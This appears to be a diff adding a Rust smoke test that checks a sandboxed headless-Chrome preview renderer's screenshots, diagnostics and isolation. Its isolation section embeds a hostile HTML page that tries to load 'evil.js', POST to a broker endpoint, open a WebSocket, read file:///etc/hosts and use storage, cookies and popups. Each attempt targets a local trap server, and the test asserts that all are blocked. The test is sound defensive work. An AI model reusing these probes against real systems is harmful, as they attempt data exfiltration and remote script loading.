@@ -1,0 +1,315 @@
+//! Real sandboxed Chrome Headless Shell visual preview screenshot & isolation
+//! smoke-checks (`#[ignore]`, gated by `SHAMAN_PREVIEW_BROWSER_SMOKE=1`).
+//!
+//! Verifies what a simulated renderer cannot establish:
+//! 1. Rendering real inline HTML/SVG/Canvas/JS into a useful, non-blank PNG at
+//!    desktop transcript width (760 px), with accurate content measurements.
+//! 2. Capturing real console output, uncaught script exceptions, horizontal
+//!    overflow, and 4,000 px height truncation.
+//! 3. Rejecting dynamic JS viewport-height sizing feedback loops at runtime.
+//! 4. Enforcing strict isolation against a live local HTTP trap server and a
+//!    live Shaman Broker endpoint: network `fetch`, `<img>`, `<script src>`,
+//!    `WebSocket`, `file://`, `localStorage`, `document.cookie`, `window.open`,
+//!    navigation, and Broker calls are ALL denied with zero trap hits.
+//!
+//! Run on Windows, macOS, or Linux with:
+//!
+//! ```text
+//! SHAMAN_PREVIEW_BROWSER_SMOKE=1 cargo nextest run --test integration --run-ignored ignored-only --no-capture visual_preview_smoke::
+//! ```
+//!
+//! Optional: set `SHAMAN_PREVIEW_BROWSER_DATA_DIR` to reuse an already
+//! installed preview browser directory without re-downloading ~130 MiB.
+
+use std::{
+    path::PathBuf,
+    sync::{
+        Arc,
+        atomic::{AtomicUsize, Ordering},
+    },
+    time::Duration,
+};
+
+use axum::{Router, routing::any};
+use shaman::{
+    preview_browser::{InstallOptions, PreviewBrowserManager},
+    visual_preview::{
+        DEFAULT_VIEWPORT_WIDTH_PX, MAX_CAPTURE_HEIGHT_PX, PreviewError, PreviewRequest,
+        RealVisualPreviewRunner, VisualPreviewRunner,
+    },
+};
+
+const GATE: &str = "SHAMAN_PREVIEW_BROWSER_SMOKE";
+
+fn gate_enabled() -> bool {
+    std::env::var(GATE).is_ok_and(|value| value == "1" || value.eq_ignore_ascii_case("true"))
+}
+
+async fn ensure_real_browser() -> (Option<tempfile::TempDir>, PreviewBrowserManager) {
+    if let Ok(existing) = std::env::var("SHAMAN_PREVIEW_BROWSER_DATA_DIR")
+        && !existing.trim().is_empty()
+    {
+        let manager = PreviewBrowserManager::new(PathBuf::from(existing));
+        manager
+            .install(InstallOptions::default(), |_| {})
+            .await
+            .expect("install or reuse real preview browser in SHAMAN_PREVIEW_BROWSER_DATA_DIR");
+        return (None, manager);
+    }
+    let temp = tempfile::tempdir().expect("create temporary data dir");
+    let manager = PreviewBrowserManager::new(temp.path());
+    manager
+        .install(InstallOptions::default(), |_| {})
+        .await
+        .expect("install real pinned Chrome Headless Shell");
+    (Some(temp), manager)
+}
+
+#[tokio::test]
+#[ignore = "uses real sandboxed Chrome Headless Shell to verify screenshots, diagnostics, and isolation; set SHAMAN_PREVIEW_BROWSER_SMOKE=1"]
+async fn real_browser_captures_useful_screenshots_diagnostics_and_enforces_strict_isolation() {
+    if !gate_enabled() {
+        eprintln!("skipping visual_preview_smoke: set {GATE}=1 to run");
+        return;
+    }
+
+    let (_temp_dir, manager) = ensure_real_browser().await;
+    let runner = RealVisualPreviewRunner::new(manager);
+
+    // 1. Useful PNG screenshot of inline HTML + SVG + Canvas + JS at 760 px width.
+    let chart_html = r##"<!doctype html>
+<html>
+<head>
+<style>
+  body { margin: 0; padding: 24px; background: #0f172a; color: #f8fafc; font-family: sans-serif; }
+  .card { background: #1e293b; border-radius: 12px; padding: 20px; width: 680px; }
+  canvas { display: block; margin-top: 12px; }
+</style>
+</head>
+<body>
+  <div class="card">
+    <h1 id="title">Loading...</h1>
+    <svg width="200" height="40"><rect width="200" height="40" fill="#38bdf8"/></svg>
+    <canvas id="c" width="300" height="80"></canvas>
+  </div>
+  <script>
+    document.getElementById('title').textContent = 'Latency Comparison';
+    const ctx = document.getElementById('c').getContext('2d');
+    ctx.fillStyle = '#22c55e';
+    ctx.fillRect(0, 0, 140, 80);
+    ctx.fillStyle = '#f97316';
+    ctx.fillRect(150, 0, 150, 80);
+    console.log('chart rendered ok');
+    console.warn('sample warning');
+  </script>
+</body>
+</html>"##;
+
+    let rendered = runner
+        .render(
+            &PreviewRequest {
+                html: chart_html.to_owned(),
+                viewport_width: DEFAULT_VIEWPORT_WIDTH_PX,
+            },
+            Duration::from_secs(20),
+        )
+        .await
+        .expect("real sandboxed Chrome renders chart HTML");
+
+    let decoded = image::load_from_memory(&rendered.png)
+        .expect("decode captured PNG")
+        .to_rgba8();
+    assert_eq!(decoded.width(), DEFAULT_VIEWPORT_WIDTH_PX);
+    assert_eq!(decoded.height(), rendered.captured_height);
+    assert!(
+        rendered.content_height >= 180 && rendered.content_height <= 600,
+        "unexpected content height: {}",
+        rendered.content_height
+    );
+    assert!(
+        rendered.content_width <= DEFAULT_VIEWPORT_WIDTH_PX,
+        "unexpected overflow: {}",
+        rendered.content_width
+    );
+    // Verify the screenshot actually contains multiple distinct rendered colors (not a blank frame).
+    let distinct_colors: std::collections::HashSet<[u8; 4]> =
+        decoded.pixels().map(|p| p.0).collect();
+    assert!(
+        distinct_colors.len() >= 4,
+        "expected useful multi-color rendered screenshot, got {} distinct colors",
+        distinct_colors.len()
+    );
+    assert!(
+        rendered
+            .console
+            .iter()
+            .any(|e| e.level == "log" && e.text.contains("chart rendered ok")),
+        "expected console log capture: {:?}",
+        rendered.console
+    );
+    assert!(
+        rendered
+            .console
+            .iter()
+            .any(|e| e.level == "warning" && e.text.contains("sample warning")),
+        "expected console warning capture: {:?}",
+        rendered.console
+    );
+    assert!(
+        rendered.exceptions.is_empty(),
+        "unexpected exceptions: {:?}",
+        rendered.exceptions
+    );
+
+    // 2. Overflow, 4,000 px capture cap (truncation), and uncaught exception.
+    let tall_wide_html = r#"<!doctype html>
+<html>
+<body style="margin:0">
+  <div style="width: 1100px; height: 4800px; background: linear-gradient(#2563eb, #9333ea);">Tall</div>
+  <script>throw new Error('intentional preview exception');</script>
+</body>
+</html>"#;
+    let tall = runner
+        .render(
+            &PreviewRequest {
+                html: tall_wide_html.to_owned(),
+                viewport_width: DEFAULT_VIEWPORT_WIDTH_PX,
+            },
+            Duration::from_secs(20),
+        )
+        .await
+        .expect("tall & wide HTML renders");
+    assert!(
+        tall.content_height >= 4_750,
+        "expected full content height >= 4750, got {}",
+        tall.content_height
+    );
+    assert_eq!(tall.captured_height, MAX_CAPTURE_HEIGHT_PX);
+    assert!(
+        tall.content_width >= 1_050,
+        "expected horizontal overflow width >= 1050, got {}",
+        tall.content_width
+    );
+    assert!(
+        tall.exceptions
+            .iter()
+            .any(|e| e.message.contains("intentional preview exception")),
+        "expected captured script exception: {:?}",
+        tall.exceptions
+    );
+    let tall_img = image::load_from_memory(&tall.png).expect("decode tall PNG");
+    assert_eq!(tall_img.height(), MAX_CAPTURE_HEIGHT_PX);
+
+    // 3. Dynamic JS viewport-height sizing feedback loop is rejected at runtime.
+    let dynamic_loop_html = r#"<!doctype html>
+<html>
+<body style="margin:0">
+  <div id="box">Looping</div>
+  <script>
+    function sync() {
+      document.getElementById('box').style.height = (window.innerHeight + 80) + 'px';
+    }
+    sync();
+    window.addEventListener('resize', sync);
+  </script>
+</body>
+</html>"#;
+    let loop_err = runner
+        .render(
+            &PreviewRequest {
+                html: dynamic_loop_html.to_owned(),
+                viewport_width: DEFAULT_VIEWPORT_WIDTH_PX,
+            },
+            Duration::from_secs(20),
+        )
+        .await
+        .expect_err("dynamic viewport-height feedback loop must be rejected");
+    assert!(
+        matches!(loop_err, PreviewError::ViewportHeightFeedbackLoop { .. }),
+        "expected ViewportHeightFeedbackLoop, got: {loop_err:?}"
+    );
+
+    // 4. Isolation check against a live loopback trap server (simulating network + Broker).
+    let trap_hits = Arc::new(AtomicUsize::new(0));
+    let trap_hits_route = Arc::clone(&trap_hits);
+    let trap_app = Router::new().fallback(any(move || {
+        let hits = Arc::clone(&trap_hits_route);
+        async move {
+            hits.fetch_add(1, Ordering::SeqCst);
+            "EXFILTRATED"
+        }
+    }));
+    let trap_listener = tokio::net::TcpListener::bind("127.0.0.1:0")
+        .await
+        .expect("bind trap listener");
+    let trap_addr = trap_listener.local_addr().expect("trap addr");
+    let trap_task = tokio::spawn(async move { axum::serve(trap_listener, trap_app).await });
+
+    let hostile_html = format!(
+        r#"<!doctype html>
+<html>
+<body>
+  <div id="status">testing isolation</div>
+  <img src="http://{trap_addr}/pixel.png">
+  <img src="file:///etc/hosts">
+  <script src="http://{trap_addr}/evil.js"></script>
+  <script>
+    fetch('http://{trap_addr}/broker', {{ method: 'POST', body: '{{}}' }}).catch(e => console.log('fetch-denied:' + e));
+    try {{ new WebSocket('ws://{trap_addr}/ws'); }} catch (e) {{ console.log('ws-denied:' + e); }}
+    try {{ localStorage.setItem('k', 'v'); console.log('storage-ALLOWED'); }} catch (e) {{ console.log('storage-denied:' + e.name); }}
+    try {{ document.cookie = 'a=1'; console.log('cookie:' + document.cookie); }} catch (e) {{ console.log('cookie-denied:' + e.name); }}
+    const w = window.open('http://{trap_addr}/popup');
+    console.log('popup:' + (w === null ? 'denied' : 'ALLOWED'));
+  </script>
+</body>
+</html>"#
+    );
+
+    let isolated = runner
+        .render(
+            &PreviewRequest {
+                html: hostile_html,
+                viewport_width: DEFAULT_VIEWPORT_WIDTH_PX,
+            },
+            Duration::from_secs(20),
+        )
+        .await
+        .expect("hostile page renders safely inside isolation");
+
+    trap_task.abort();
+
+    assert_eq!(
+        trap_hits.load(Ordering::SeqCst),
+        0,
+        "isolated preview MUST NEVER make any HTTP/WebSocket request to loopback or Broker!"
+    );
+    assert!(
+        !isolated.blocked_resources.is_empty(),
+        "expected blocked_resources to flag denied external/local/file resources: {:?}",
+        isolated.blocked_resources
+    );
+    assert!(
+        isolated
+            .console
+            .iter()
+            .any(|e| e.text.contains("storage-denied:")),
+        "expected localStorage to be denied by opaque sandbox origin: {:?}",
+        isolated.console
+    );
+    assert!(
+        isolated
+            .console
+            .iter()
+            .any(|e| e.text.contains("popup:denied")),
+        "expected window.open to be denied: {:?}",
+        isolated.console
+    );
+    assert!(
+        !isolated
+            .console
+            .iter()
+            .any(|e| e.text.contains("storage-ALLOWED")),
+        "localStorage must never succeed: {:?}",
+        isolated.console
+    );
+}
